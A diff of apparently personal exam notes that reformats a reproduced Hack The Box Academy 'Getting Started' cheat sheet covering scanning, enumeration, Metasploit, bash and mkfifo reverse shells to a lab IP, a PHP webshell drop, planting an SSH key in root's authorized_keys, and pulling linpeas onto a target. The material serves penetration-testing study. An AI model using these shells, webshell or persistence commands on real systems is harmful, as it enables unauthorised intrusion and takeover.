@@ -89,15 +89,19 @@ State: what point you're stuck at (user/root), what steps you've already taken, 
 ## Tools & Commands
 Full official module cheatsheet (HTB Academy "Getting Started" cheat sheet), reproduced for exam reference:
 
-```
 ### Basic Tools -- General
+
+```
 sudo openvpn user.ovpn              # Connect to HTB lab VPN
 ifconfig / ip a                     # Show our IP address
 netstat -rn                         # Show networks reachable via the VPN
 ssh user@10.10.10.10                # SSH to a remote server
 ftp 10.129.42.253                   # FTP to a remote server
+```
 
 ### tmux
+
+```
 tmux                                 # Start tmux
 ctrl+b                               # default prefix key
 prefix c                             # new window
@@ -105,8 +109,11 @@ prefix 1                             # switch to window N
 prefix shift+%                       # split pane vertically
 prefix shift+quote                   # split pane horizontally
 prefix ->                            # switch to the pane on the right
+```
 
 ### Vim
+
+```
 vim file                             # open file with vim
 esc then i                           # enter INSERT mode
 esc                                  # back to NORMAL mode
@@ -117,8 +124,11 @@ p                                     # paste
 :w                                   # write/save
 :q!                                  # quit without saving
 :wq                                  # write and quit
+```
 
 ### Pentesting -- Service Scanning
+
+```
 nmap 10.129.42.253
 nmap -sV -sC -p- 10.129.42.253
 locate scripts/citrix                                         # list available nmap NSE scripts
@@ -128,16 +138,22 @@ smbclient -N -L 10.129.42.253                                  # list SMB shares
 smbclient //10.129.42.253/users                                # connect to an SMB share
 snmpwalk -v 2c -c public 10.129.42.253 1.3.6.1.2.1.1.5.0
 onesixtyone -c dict.txt 10.129.42.254                           # brute force SNMP community string
+```
 
 ### Pentesting -- Web Enumeration
+
+```
 gobuster dir -u http://10.10.10.121/ -w /usr/share/dirb/wordlists/common.txt
 gobuster dns -d inlanefreight.com -w /usr/share/SecLists/Discovery/DNS/namelist.txt
 curl -IL https://www.inlanefreight.com         # grab website banner/headers
 whatweb 10.10.10.121                           # webserver/cert details
 curl 10.10.10.121/robots.txt
 ctrl+U                                         # view page source (Firefox)
+```
 
 ### Pentesting -- Public Exploits
+
+```
 searchsploit openssh 7.2
 msfconsole
 search exploit eternalblue
@@ -146,8 +162,11 @@ show options
 set RHOSTS 10.10.10.40
 check
 exploit
+```
 
 ### Pentesting -- Using Shells
+
+```
 nc -lvnp 1234                                                        # start a listener
 bash -c 'bash -i >& /dev/tcp/10.10.10.10/1234 0>&1'                  # reverse shell (target side)
 rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 10.10.10.10 1234 >/tmp/f   # reverse shell, mkfifo variant
@@ -157,8 +176,11 @@ python -c 'import pty; pty.spawn("/bin/bash")'                        # upgrade 
 # method 2: ctrl+z, then: stty raw -echo, then: fg + Enter (press Enter twice)
 echo '<?php system($_GET["cmd"]);?>' > /var/www/html/shell.php        # drop a webshell
 curl http://SERVER_IP:PORT/shell.php?cmd=id                           # use the webshell
+```
 
 ### Pentesting -- Privilege Escalation
+
+```
 ./linpeas.sh                                     # automated Linux privesc enumeration
 sudo -l                                          # list current user's sudo privileges
 sudo -u user /bin/echo Hello World!              # run a command as another user via sudo
@@ -167,8 +189,11 @@ sudo su user -                                   # switch to another user (if su
 ssh-keygen -f key                                # generate a new SSH keypair
 echo "ssh-rsa AAAAB...SNIP...M= user@parrot" >> /root/.ssh/authorized_keys
 ssh root@10.10.10.10 -i key                      # SSH in with the generated private key
+```
 
 ### Pentesting -- Transferring Files
+
+```
 python3 -m http.server 8000                                  # quick local webserver
 wget http://10.10.14.1:8000/linpeas.sh                        # download on target (wget)
 curl http://10.10.14.1:8000/linenum.sh -o linenum.sh          # download on target (curl)
